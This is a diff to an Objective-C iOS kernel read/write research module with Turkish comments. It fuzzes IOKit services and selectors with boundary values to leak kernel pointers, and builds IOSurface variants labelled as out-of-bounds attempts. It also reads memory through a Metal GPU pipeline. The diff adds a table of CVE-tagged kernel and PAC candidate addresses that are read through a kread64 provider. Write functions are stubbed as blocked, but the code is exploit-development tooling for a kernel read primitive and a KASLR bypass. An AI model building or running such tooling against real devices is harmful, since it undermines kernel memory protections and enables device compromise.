@@ -8,33 +8,59 @@
 #include "kernel_rw.h"
 #include "PanicPrevention.h"
 
-/* Tek bayrakla mock krw_provider_t test modunu acip kapatma (0 = kapali, 1 = acik) */
+/* Mock krw_provider_t test modu (0 = kapali, 1 = acik) */
 #ifndef OBSERVER_MOCK_PROVIDER_ENABLED
 #define OBSERVER_MOCK_PROVIDER_ENABLED 0
 #endif
 
-/* Ek IOKit / IOSurface salt-okunur karsilastirma taramasi (0 = kapali, 1 = acik) */
+/* Salt-okunur IOKit ve IOSurface matris kontrolu (0 = kapali, 1 = acik) */
 #ifndef OBSERVER_SURFACE_MATRIX_ENABLED
 #define OBSERVER_SURFACE_MATRIX_ENABLED 1
 #endif
 
-/* AGX type=1 secici/komut ve JPEG registry/yapi genisletilmis tarama (0 = kapali, 1 = acik) */
+/* AGX type=1 ve AppleJPEGDriver derin salt-okunur kontrolu (0 = kapali, 1 = acik) */
 #ifndef OBSERVER_DEEP_PROBE_ENABLED
 #define OBSERVER_DEEP_PROBE_ENABLED 1
 #endif
 
-/* Genisletilmis sabit servis/secici taramasi (0 = kapali, 1 = acik) */
+/* Genisletilmis servis/secici taramasi (varsayilan 0: kontrollu calisma icin) */
 #ifndef OBSERVER_EXHAUSTIVE_SCAN_ENABLED
 #define OBSERVER_EXHAUSTIVE_SCAN_ENABLED 0
 #endif
 
-/* Tum IOService kayitlari, tip=0..8, secici=0..128 ve genis parametre taramasi (0 = kapali, 1 = acik) */
+/* Tum IOService taramasi (varsayilan 0: uzun surme ve gurultuyu azaltmak icin) */
 #ifndef OBSERVER_FULL_SWEEP_ENABLED
-#define OBSERVER_FULL_SWEEP_ENABLED 1
+#define OBSERVER_FULL_SWEEP_ENABLED 0
 #endif
 
-extern mach_port_t bootstrap_port;
-extern kern_return_t bootstrap_look_up(mach_port_t bp, const char *service_name, mach_port_t *sp);
+/* Raporlarda gecen aday / referans adres ve sabitler (dogrulama amacli salt-okunur log) */
+typedef struct {
+    const char *tag;
+    const char *cve_or_area;
+    uint64_t addr;
+} observer_addr_candidate_t;
+
+static const observer_addr_candidate_t kCandidateAddrs[] = {
+    { "COMP_ZLIB_27_2",      "CVE-2026-132470 (UNMAPPED)",  0xFFFFFFF008BCE040ULL },
+    { "COMP_ZLIB_27_3",      "CVE-2026-132470 (UNMAPPED)",  0xFFFFFFF008BE52BCULL },
+    { "USB_BOS_CAP_27_2",    "CVE-2026-132539 (UNMAPPED)",  0xFFFFFFF009B45DACULL },
+    { "USB_BOS_CAP_27_3",    "CVE-2026-132539 (UNMAPPED)",  0xFFFFFFF009B82040ULL },
+    { "ANE_STATS_27_0",      "processStatsBuffer (SHAPE)",  0x0000000008D2CDB8ULL },
+    { "ANE_STATS_27_2",      "processStatsBuffer (SHAPE)",  0x0000000008CB5C6CULL },
+    { "ANE_STATS_27_3",      "processStatsBuffer (SHAPE)",  0x0000000008DC1910ULL },
+    { "ANE_STATS_SCALE",     "processStatsBuffer (SHAPE)",  0x0000000008D66290ULL },
+    { "ANE_LIVEIN_27_2",     "CVE-2026-113923 (SHAPE)",     0xFFFFFFF008D40108ULL },
+    { "ANE_LIVEIN_27_3",     "CVE-2026-113923 (SHAPE)",     0xFFFFFFF008D7CB5CULL },
+    { "ANE_LIVEIN_OFF_27_3", "CVE-2026-113923 (SHAPE)",     0xFFFFFFF008D7E820ULL },
+    { "PHYS_TO_KV_ENF_1",    "phystokv_reason (UNMAPPED)",  0xFFFFFFF00ADDCE58ULL },
+    { "PHYS_TO_KV_ENF_2",    "phystokv_reason (UNMAPPED)",  0xFFFFFFF00ADDCE78ULL },
+    { "HID_UC_V44_27_2",     "IOHIDFamily (UNMAPPED)",      0xFFFFFFF00A171D64ULL },
+    { "HID_UC_V44_27_3",     "IOHIDFamily (UNMAPPED)",      0xFFFFFFF00A1AFA14ULL },
+    { "PAC_CAND_1",          "CVE-2026-113926 (UNMAPPED)",  0xFFFFFFF00AC3E450ULL },
+    { "PAC_CAND_2",          "CVE-2026-113926 (UNMAPPED)",  0xFFFFFFF00AE498B0ULL },
+    { "PAC_CAND_3",          "CVE-2026-113926 (UNMAPPED)",  0xFFFFFFF00B2DECF8ULL },
+    { "PAC_CAND_4",          "CVE-2026-113926 (UNMAPPED)",  0xFFFFFFF00B453434ULL }
+};
 
 static io_connect_t gConn = 0;
 static io_connect_t gAgxConn = 0;
@@ -79,7 +105,7 @@ static uint64_t mock_provider_kread64(uint64_t kaddr) {
 }
 
 static void mock_provider_cleanup(void) {
-    observer_log(@"[MockProvider] cleanup çağrıldı.");
+    observer_log(@"[MockProvider] cleanup cagrildi.");
 }
 
 static const krw_provider_t kMockProvider = {
@@ -103,7 +129,7 @@ static void sync_mock_provider_state(void) {
 void krw_set_mock_provider_enabled(bool enabled) {
     gMockRuntimeFlag = enabled;
     sync_mock_provider_state();
-    observer_log(@"[MockProvider] çalışma zamanı bayrağı -> %s", enabled ? "AÇIK" : "KAPALI");
+    observer_log(@"[MockProvider] calisma zamani bayragi -> %s", enabled ? "ACIK" : "KAPALI");
 }
 
 bool krw_is_mock_provider_enabled(void) {
@@ -133,21 +159,10 @@ static void observer_log(NSString *fmt, ...) {
     }
 }
 
-uint64_t krw_get_kernel_base(void) {
-    return gKernelBase;
-}
-
-uint64_t krw_get_kernel_slide(void) {
-    return gKernelSlide;
-}
-
-uint64_t krw_get_agx_va(void) {
-    return (gRawGpuVa != 0) ? gRawGpuVa : gAgxVa;
-}
-
-uint64_t krw_get_agx_span(void) {
-    return gAgxSpan;
-}
+uint64_t krw_get_kernel_base(void) { return gKernelBase; }
+uint64_t krw_get_kernel_slide(void) { return gKernelSlide; }
+uint64_t krw_get_agx_va(void) { return (gRawGpuVa != 0) ? gRawGpuVa : gAgxVa; }
+uint64_t krw_get_agx_span(void) { return gAgxSpan; }
 
 static bool verify_kernel_va_range(uint64_t va) {
     return (va >= 0xFFFFFF8000000000ULL && (va & 0x7ULL) == 0);
@@ -170,6 +185,28 @@ static const char *classify_non_kva_word(uint64_t val) {
     if (val >= 0x100000000ULL && val < 0x10000000000ULL) return "user_ptr_like";
     if (val <= 0x10000000ULL) return "size_or_flags";
     return "other_64bit";
+}
+
+/* Aday adreslerin guvenlik siniri ve gecici krw_provider uzerinden salt-okunur kontrolu */
+static void audit_candidate_addresses(void) {
+    size_t count = sizeof(kCandidateAddrs) / sizeof(kCandidateAddrs[0]);
+    for (size_t i = 0; i < count; i++) {
+        observer_addr_candidate_t item = kCandidateAddrs[i];
+        bool validRange = verify_kernel_va_range(item.addr);
+        bool policyOk = pp_validate_kernel_address(item.addr);
+
+        if (gCustomProvider != NULL && gCustomProvider->kread64 != NULL && policyOk && pp_acquire_execution_lock()) {
+            uint64_t word = gCustomProvider->kread64(item.addr);
+            pp_release_execution_lock();
+            observer_log(@"[AddrAudit:%s] %s addr=0x%llx range=%d policy=%d val=0x%llx",
+                         item.tag, item.cve_or_area, (unsigned long long)item.addr,
+                         validRange ? 1 : 0, policyOk ? 1 : 0, (unsigned long long)word);
+        } else {
+            observer_log(@"[AddrAudit:%s] %s addr=0x%llx range=%d policy=%d (kread64_pasif)",
+                         item.tag, item.cve_or_area, (unsigned long long)item.addr,
+                         validRange ? 1 : 0, policyOk ? 1 : 0);
+        }
+    }
 }
 
 static NSString *normal_xml(void) {
@@ -205,7 +242,6 @@ static NSString *build_surface_xml_variant(surface_variant_t v, int variantMode)
                 "</dict></plist>\n",
                 (long long)v.width, (long long)v.height, (long long)v.bytesPerRow];
     }
-
     return normal_xml();
 }
 
@@ -376,28 +412,12 @@ static void probe_every_service_and_param(void) {
     }
 
     uint64_t sweepVals[] = {
-        0ULL,
-        1ULL,
-        2ULL,
-        4ULL,
-        8ULL,
-        0x10ULL,
-        0x100ULL,
-        0x1000ULL,
-        0x4000ULL,
-        0x10000ULL,
-        0x100000ULL,
-        0x40000000ULL,
-        0x7FFFFFFFULL,
-        0xFFFFFFFFULL,
-        0xFFFFFF8000000000ULL,
-        0xFFFFFFFFFFFFFFFFULL
+        0ULL, 1ULL, 2ULL, 4ULL, 8ULL, 0x10ULL, 0x100ULL, 0x1000ULL,
+        0x4000ULL, 0x10000ULL, 0x100000ULL, 0x40000000ULL,
+        0x7FFFFFFFULL, 0xFFFFFFFFULL, 0xFFFFFF8000000000ULL, 0xFFFFFFFFFFFFFFFFULL
     };
-
     size_t sweepSizes[] = { 0, 8, 16, 64, 256, 1024 };
-    uint32_t svcCount = 0;
-    uint32_t openCount = 0;
-    uint32_t hitCount = 0;
+    uint32_t svcCount = 0, openCount = 0, hitCount = 0;
     const uint32_t maxHitLogs = 120;
 
     io_service_t svc = 0;
@@ -427,7 +447,6 @@ static void probe_every_service_and_param(void) {
 
                     kern_return_t kr = IOConnectCallMethod(conn, sel, scIn, 4, NULL, 0,
                                                            scOut, &scOutCnt, stOut, &stSz);
-
                     uint64_t w0 = 0, w1 = 0, w2 = 0, w3 = 0;
                     memcpy(&w0, stOut + 0x00, sizeof(w0));
                     memcpy(&w1, stOut + 0x08, sizeof(w1));
@@ -449,8 +468,7 @@ static void probe_every_service_and_param(void) {
                     if (kva != 0 || ((notable || nonZero) && hitCount < maxHitLogs)) {
                         hitCount++;
                         observer_log(@"[FullSweep:%s:t=%u:sel=%u:v=0x%llx] kr=0x%x sc=[0x%llx,0x%llx] w=[0x%llx,0x%llx] kva=0x%llx",
-                                     className, openType, sel,
-                                     (unsigned long long)sweepVals[vi],
+                                     className, openType, sel, (unsigned long long)sweepVals[vi],
                                      kr, scOut[0], scOut[1], w0, w1, (unsigned long long)kva);
                     }
                 }
@@ -462,7 +480,6 @@ static void probe_every_service_and_param(void) {
                         *(uint64_t *)(bufIn + 0) = 0x1ULL;
                         *(uint64_t *)(bufIn + 8) = 0xFFFFFFFFFFFFFFFFULL;
                     }
-
                     uint64_t scOut[2] = {0};
                     uint32_t scOutCnt = 2;
                     uint8_t stOut[256] = {0};
@@ -488,18 +505,14 @@ static void probe_every_service_and_param(void) {
                     if (kva != 0 || ((notable || nonZero) && hitCount < maxHitLogs)) {
                         hitCount++;
                         observer_log(@"[FullSweep:%s:t=%u:sel=%u:sz=%zu] kr=0x%x sc0=0x%llx w=[0x%llx,0x%llx] kva=0x%llx",
-                                     className, openType, sel, sz,
-                                     kr, scOut[0], w0, w1, (unsigned long long)kva);
+                                     className, openType, sel, sz, kr, scOut[0], w0, w1, (unsigned long long)kva);
                     }
                 }
             }
-
             IOServiceClose(conn);
         }
-
         IOObjectRelease(svc);
     }
-
     IOObjectRelease(iter);
     observer_log(@"[FullSweep] bitti: svcs=%u opens=%u hits=%u", svcCount, openCount, hitCount);
 }
@@ -508,35 +521,14 @@ static void probe_every_service_and_param(void) {
 #if OBSERVER_EXHAUSTIVE_SCAN_ENABLED
 static void probe_all_services_exhaustive(void) {
     const char *svcList[] = {
-        "IOSurfaceRoot",
-        "IOMobileFramebuffer",
-        "AppleJPEGDriver",
-        "AppleAVE2Driver",
-        "AppleH13CamIn",
-        "AppleSPU",
-        "AppleSEPManager",
-        "IOHIDSystem",
-        "AGXAcceleratorG14",
-        "AGXAcceleratorG14P",
-        "AGXAccelerator",
-        "IOAccelerator"
+        "IOSurfaceRoot", "IOMobileFramebuffer", "AppleJPEGDriver", "AppleAVE2Driver",
+        "AppleH13CamIn", "AppleSPU", "AppleSEPManager", "IOHIDSystem",
+        "AGXAcceleratorG14", "AGXAcceleratorG14P", "AGXAccelerator", "IOAccelerator"
     };
-
     uint64_t scalarSweep[] = {
-        0ULL,
-        1ULL,
-        2ULL,
-        4ULL,
-        8ULL,
-        0x10ULL,
-        0x1000ULL,
-        0x10000ULL,
-        0x40000000ULL,
-        0xFFFFFFFFULL,
-        0xFFFFFF8000000000ULL,
-        0xFFFFFFFFFFFFFFFFULL
+        0ULL, 1ULL, 2ULL, 4ULL, 8ULL, 0x10ULL, 0x1000ULL, 0x10000ULL,
+        0x40000000ULL, 0xFFFFFFFFULL, 0xFFFFFF8000000000ULL, 0xFFFFFFFFFFFFFFFFULL
     };
-
     size_t structSizes[] = { 0, 8, 16, 64, 256 };
     uint32_t loggedHits = 0;
     const uint32_t maxLoggedHits = 60;
@@ -547,7 +539,6 @@ static void probe_all_services_exhaustive(void) {
             observer_log(@"[AllProbe:svc=%s] bulunamadi", svcList[i]);
             continue;
         }
-
         for (uint32_t openType = 0; openType <= 4; openType++) {
             io_connect_t conn = 0;
             kern_return_t okr = IOServiceOpen(svc, mach_task_self(), openType, &conn);
@@ -563,7 +554,6 @@ static void probe_all_services_exhaustive(void) {
 
                     kern_return_t kr = IOConnectCallMethod(conn, sel, scIn, 2, NULL, 0,
                                                            scOut, &scOutCnt, stOut, &stSz);
-
                     uint64_t w0 = 0, w1 = 0;
                     memcpy(&w0, stOut + 0, sizeof(w0));
                     memcpy(&w1, stOut + 8, sizeof(w1));
@@ -581,56 +571,15 @@ static void probe_all_services_exhaustive(void) {
                     if (kvaHit != 0 || ((notableKr || nonZero) && loggedHits < maxLoggedHits)) {
                         loggedHits++;
                         observer_log(@"[AllProbe:%s:t=%u:sel=%u:sc=0x%llx] kr=0x%x scOut=[0x%llx,0x%llx] w=[0x%llx,0x%llx] kva=0x%llx",
-                                     svcList[i], openType, sel,
-                                     (unsigned long long)scalarSweep[si],
+                                     svcList[i], openType, sel, (unsigned long long)scalarSweep[si],
                                      kr, scOut[0], scOut[1], w0, w1, (unsigned long long)kvaHit);
                     }
                 }
-
-                for (size_t zi = 0; zi < sizeof(structSizes) / sizeof(structSizes[0]); zi++) {
-                    size_t sz = structSizes[zi];
-                    uint8_t *bufIn = (sz > 0) ? calloc(1, sz) : NULL;
-                    if (bufIn && sz >= 8) {
-                        *(uint64_t *)bufIn = 0x1ULL;
-                    }
-
-                    uint64_t scOut[2] = {0};
-                    uint32_t scOutCnt = 2;
-                    uint8_t stOut[128] = {0};
-                    size_t stSz = sizeof(stOut);
-
-                    kern_return_t kr = IOConnectCallMethod(conn, sel, NULL, 0, bufIn, sz,
-                                                           scOut, &scOutCnt, stOut, &stSz);
-                    free(bufIn);
-
-                    uint64_t w0 = 0, w1 = 0;
-                    memcpy(&w0, stOut + 0, sizeof(w0));
-                    memcpy(&w1, stOut + 8, sizeof(w1));
-
-                    uint64_t kvaHit = extract_kva_candidate(scOut[0]);
-                    if (!kvaHit) kvaHit = extract_kva_candidate(w0);
-                    if (!kvaHit) kvaHit = extract_kva_candidate(w1);
-
-                    bool nonZero = (scOut[0] != 0 || w0 != 0 || w1 != 0);
-                    bool notableKr = (kr != (kern_return_t)0xe00002c2 &&
-                                      kr != (kern_return_t)0xe00002bc &&
-                                      kr != (kern_return_t)0xe00002c7);
-
-                    if (kvaHit != 0 || ((notableKr || nonZero) && loggedHits < maxLoggedHits)) {
-                        loggedHits++;
-                        observer_log(@"[AllProbe:%s:t=%u:sel=%u:stIn=%zu] kr=0x%x sc0=0x%llx w=[0x%llx,0x%llx] kva=0x%llx",
-                                     svcList[i], openType, sel, sz,
-                                     kr, scOut[0], w0, w1, (unsigned long long)kvaHit);
-                    }
-                }
             }
-
             IOServiceClose(conn);
         }
-
         IOObjectRelease(svc);
     }
-
     observer_log(@"[AllProbe] tarama tamamlandi (toplam loggedHits=%u).", loggedHits);
 }
 #endif
@@ -640,7 +589,7 @@ static void probe_agx_type1_selectors_and_cmds(uint32_t sampleSid) {
     const char *svcName = "none";
     io_service_t agx = find_agx_service(&svcName);
     if (!agx) {
-        observer_log(@"[AGXProbe] AGX servisi bulunamadı.");
+        observer_log(@"[AGXProbe] AGX servisi bulunamadi.");
         return;
     }
 
@@ -694,7 +643,7 @@ static void probe_agx_type1_selectors_and_cmds(uint32_t sampleSid) {
 static void probe_jpeg_registry_and_extra_structs(void) {
     io_service_t s = IOServiceGetMatchingService(0, IOServiceMatching("AppleJPEGDriver"));
     if (!s) {
-        observer_log(@"[JPEGDeep] AppleJPEGDriver servisi bulunamadı.");
+        observer_log(@"[JPEGDeep] AppleJPEGDriver servisi bulunamadi.");
         return;
     }
 
@@ -767,18 +716,14 @@ static kern_return_t query_connect_attr_stub(io_connect_t connect, const char *a
 #if OBSERVER_SURFACE_MATRIX_ENABLED
 static void probe_iokit_interface_matrix(io_connect_t surfConn) {
     const char *services[] = {
-        "IOMobileFramebuffer",
-        "AppleJPEGDriver",
-        "IOSurfaceRoot",
-        "AGXAcceleratorG14",
-        "AGXAcceleratorG14P",
-        "AGXAccelerator"
+        "IOMobileFramebuffer", "AppleJPEGDriver", "IOSurfaceRoot",
+        "AGXAcceleratorG14", "AGXAcceleratorG14P", "AGXAccelerator"
     };
 
     for (size_t i = 0; i < sizeof(services) / sizeof(services[0]); i++) {
         io_service_t s = IOServiceGetMatchingService(0, IOServiceMatching(services[i]));
         if (!s) {
-            observer_log(@"[Matrix:svc=%s] servis bulunamadı", services[i]);
+            observer_log(@"[Matrix:svc=%s] servis bulunamadi", services[i]);
             continue;
         }
 
@@ -832,8 +777,7 @@ static void probe_iokit_interface_matrix(io_connect_t surfConn) {
         }
 
         observer_log(@"[Matrix:surf=%s] sid=%u cKr=0x%x alloc=0x%zx bpr=0x%llx pf=0x%llx",
-                     sp.label, sid, cKr, allocSz,
-                     (unsigned long long)bprVal, (unsigned long long)pfVal);
+                     sp.label, sid, cKr, allocSz, (unsigned long long)bprVal, (unsigned long long)pfVal);
     }
 }
 #endif
@@ -859,12 +803,9 @@ static void probe_alt_service_queries(void) {
             kern_return_t ckr = IOConnectCallMethod(c, 0, NULL, 0, NULL, 0,
                                                       scalarOut, &scalarOutCnt,
                                                       structOut, &structOutSz);
-            uint64_t s0 = scalarOut[0];
-            uint64_t s1 = scalarOut[1];
-            uint64_t w0 = *(uint64_t *)(structOut + 0);
-            uint64_t w1 = *(uint64_t *)(structOut + 8);
             observer_log(@"[AltQuery:%s] sel0 kr=0x%x s=[0x%llx,0x%llx] st=[0x%llx,0x%llx] sz=0x%zx",
-                         svcNames[i], ckr, s0, s1, w0, w1, structOutSz);
+                         svcNames[i], ckr, scalarOut[0], scalarOut[1],
+                         *(uint64_t *)(structOut + 0), *(uint64_t *)(structOut + 8), structOutSz);
 
             IOServiceClose(c);
         }
@@ -891,7 +832,7 @@ static bool create_read_pipeline(void) {
     NSError *err = nil;
     id<MTLLibrary> lib = [gDev newLibraryWithSource:src options:nil error:&err];
     if (!lib) {
-        observer_log(@"Metal library hatası: %@", err);
+        observer_log(@"Metal library hatasi: %@", err);
         return false;
     }
 
@@ -909,7 +850,7 @@ static uint64_t raw_gpu_read64_on_buf(id<MTLBuffer> buf, int64_t delta, bool *ou
     if (out_ok) *out_ok = false;
     if (!buf || !gRd64Pso || !gQueue || !gScratchOutBuf) return 0;
     if (!pp_validate_gpu_offset(delta)) {
-        observer_log(@"Geçersiz/pencere dışı delta engellendi: 0x%llx", (long long)delta);
+        observer_log(@"Gecersiz/pencere disi delta engellendi: 0x%llx", (long long)delta);
         return 0;
     }
 
@@ -947,7 +888,6 @@ static uint64_t scan_window_deltas(id<MTLBuffer> buf, void *cpuBase, size_t allo
         0x50000LL, 0x80000LL, 0x100000LL, 0x180000LL, 0x200000LL, 0x300000LL,
         0x3ffff8LL
     };
-
     int64_t boundaryOffsets[] = {
         -0x10LL, -0x8LL, 0x0LL, 0x8LL, 0x10LL, 0x40LL, 0x100LL, 0x1000LL, 0x4000LL, 0x10000LL
     };
@@ -1026,7 +966,7 @@ int krw_init(void) {
     if (gKernelBase != 0 && verify_kernel_va_range(gKernelBase)) return KRW_SUCCESS;
 
     if (gCustomProvider != NULL && gCustomProvider->init != NULL) {
-        observer_log(@"Özel krw_provider aktif; provider->init çağrılıyor.");
+        observer_log(@"Ozel krw_provider aktif; provider->init cagriliyor.");
         uint64_t kbase = 0;
         uint64_t kslide = 0;
         int ret = gCustomProvider->init(&kbase, &kslide);
@@ -1038,12 +978,14 @@ int krw_init(void) {
         gKernelBase = kbase;
         gKernelSlide = kslide;
         gAgxVa = kbase;
-        observer_log(@"Özel krw_provider hazır: KBase=0x%llx KSlide=0x%llx",
+        observer_log(@"Ozel krw_provider hazir: KBase=0x%llx KSlide=0x%llx",
                      (unsigned long long)gKernelBase, (unsigned long long)gKernelSlide);
         run_custom_provider_smoke_test();
+        audit_candidate_addresses();
         return KRW_SUCCESS;
     }
 
+    audit_candidate_addresses();
     probe_alt_service_queries();
 
 #if OBSERVER_EXHAUSTIVE_SCAN_ENABLED
@@ -1056,14 +998,14 @@ int krw_init(void) {
 
     io_service_t svc = IOServiceGetMatchingService(0, IOServiceMatching("IOSurfaceRoot"));
     if (!svc) {
-        observer_log(@"IOSurfaceRoot servisi bulunamadı.");
+        observer_log(@"IOSurfaceRoot servisi bulunamadi.");
         return KRW_ERR_SERVICE_NOT_FOUND;
     }
 
     kern_return_t kr = IOServiceOpen(svc, mach_task_self(), 0, &gConn);
     IOObjectRelease(svc);
     if (kr != KERN_SUCCESS) {
-        observer_log(@"IOSurfaceRoot IOServiceOpen başarısız: kr=0x%x", kr);
+        observer_log(@"IOSurfaceRoot IOServiceOpen basarisiz: kr=0x%x", kr);
         return KRW_ERR_OPEN_FAILED;
     }
 
@@ -1073,7 +1015,7 @@ int krw_init(void) {
 
     kern_return_t surfKr = KERN_SUCCESS;
     gCtrlSid = create_surface(gConn, normal_xml(), &surfKr);
-    observer_log(@"Kontrol yüzey sid=%u kr=0x%x", gCtrlSid, surfKr);
+    observer_log(@"Kontrol yuzey sid=%u kr=0x%x", gCtrlSid, surfKr);
     if (!gCtrlSid) {
         return KRW_ERR_SURFACE_CREATE;
     }
@@ -1085,7 +1027,7 @@ int krw_init(void) {
     gDev = MTLCreateSystemDefaultDevice();
     gQueue = [gDev newCommandQueue];
     if (!gDev || !gQueue || !create_read_pipeline()) {
-        observer_log(@"Metal pipeline/device oluşturulamadı.");
+        observer_log(@"Metal pipeline/device olusturulamadi.");
         return KRW_ERR_METAL;
     }
 
@@ -1095,16 +1037,13 @@ int krw_init(void) {
         { 256, 256, 16384 }
     };
     int activeVariantMode = 0;
-
     uint64_t foundKva = 0;
-    int fallbackErr = KRW_ERR_F1_SURFACE;
 
     for (size_t i = 0; i < sizeof(variants) / sizeof(variants[0]); i++) {
         NSString *xml = build_surface_xml_variant(variants[i], activeVariantMode);
         kern_return_t vKr = KERN_FAILURE;
         uint32_t sid = create_surface(gConn, xml, &vKr);
         if (!sid) {
-            fallbackErr = KRW_ERR_F1_SURFACE;
             observer_log(@"[F1OOB:mode=%d:%lldx%lld:bpr=%lld] sid=0 vKr=0x%x",
                          activeVariantMode, (long long)variants[i].width,
                          (long long)variants[i].height, (long long)variants[i].bytesPerRow, vKr);
@@ -1113,8 +1052,7 @@ int krw_init(void) {
 
         IOSurfaceRef s = IOSurfaceLookup(sid);
         if (!s) {
-            fallbackErr = KRW_ERR_LOOKUP;
-            observer_log(@"[F1OOB:mode=%d:%lldx%lld:bpr=%lld] sid=%u lookup başarısız",
+            observer_log(@"[F1OOB:mode=%d:%lldx%lld:bpr=%lld] sid=%u lookup basarisiz",
                          activeVariantMode, (long long)variants[i].width,
                          (long long)variants[i].height, (long long)variants[i].bytesPerRow, sid);
             continue;
@@ -1123,7 +1061,6 @@ int krw_init(void) {
         void *base = IOSurfaceGetBaseAddress(s);
         size_t alloc = IOSurfaceGetAllocSize(s);
         if (!base || alloc == 0) {
-            fallbackErr = KRW_ERR_BASE_ADDRESS;
             CFRelease(s);
             continue;
         }
@@ -1133,9 +1070,6 @@ int krw_init(void) {
         uint64_t mapKvaCand = 0;
         kern_return_t mapKr = KERN_FAILURE;
         uint64_t ga = agx_map_sid(sid, &ac, &span, &mapKvaCand, &mapKr);
-        if (mapKr != KERN_SUCCESS || ga == 0) {
-            fallbackErr = KRW_ERR_AGX_MAP;
-        }
 
         observer_log(@"[F1OOB:mode=%d:%lldx%lld:bpr=%lld] sid=%u vKr=0x%x alloc=0x%zx ga=0x%llx span=0x%llx mapKr=0x%x",
                      activeVariantMode, (long long)variants[i].width,
@@ -1214,7 +1148,7 @@ uint64_t kread64(uint64_t kaddr) {
 bool kwrite64(uint64_t kaddr, uint64_t value) {
     (void)kaddr;
     (void)value;
-    observer_log(@"Gözlem modunda kwrite64 engellendi.");
+    observer_log(@"Gozlem modunda kwrite64 engellendi.");
     return false;
 }
 
@@ -1227,7 +1161,7 @@ uint32_t kread32(uint64_t kaddr) {
 bool kwrite32(uint64_t kaddr, uint32_t value) {
     (void)kaddr;
     (void)value;
-    observer_log(@"Gözlem modunda kwrite32 engellendi.");
+    observer_log(@"Gozlem modunda kwrite32 engellendi.");
     return false;
 }
 
